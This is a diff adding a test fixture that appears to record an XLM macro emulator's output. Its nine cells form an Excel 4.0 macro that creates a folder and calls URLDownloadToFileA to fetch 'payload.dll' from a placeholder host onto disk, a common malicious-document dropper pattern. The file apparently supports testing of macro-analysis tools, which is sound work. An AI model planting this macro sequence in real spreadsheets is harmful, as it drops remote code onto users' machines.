@@ -1,0 +1,14 @@
+name: top-level-call
+format: xls
+status: ok
+line_count: 9
+output:
+CELL:A1        , HostAction          , CALL("Kernel32","CreateDirectoryA","JCJ","C:\Datop",0)
+CELL:A2        , FullEvaluation      , SET.NAME(module,URLMON)
+CELL:A3        , FullEvaluation      , SET.NAME(proc,URLDownloadToFileA)
+CELL:A4        , FullEvaluation      , SET.NAME(sig,JJCCJJ)
+CELL:A5        , FullEvaluation      , SET.NAME(url,https://example.test/payload.dll)
+CELL:A6        , FullEvaluation      , SET.NAME(path,C:\Datop\payload.dll)
+CELL:A7        , HostAction          , CALL("URLMON","URLDownloadToFileA","JJCCJJ",0,"https://example.test/payload.dll","C:\Datop\payload.dll",0,0)
+CELL:A8        , FullEvaluation      , SET.NAME(__xlmacro_pass,true)
+CELL:A9        , End                 , HALT()
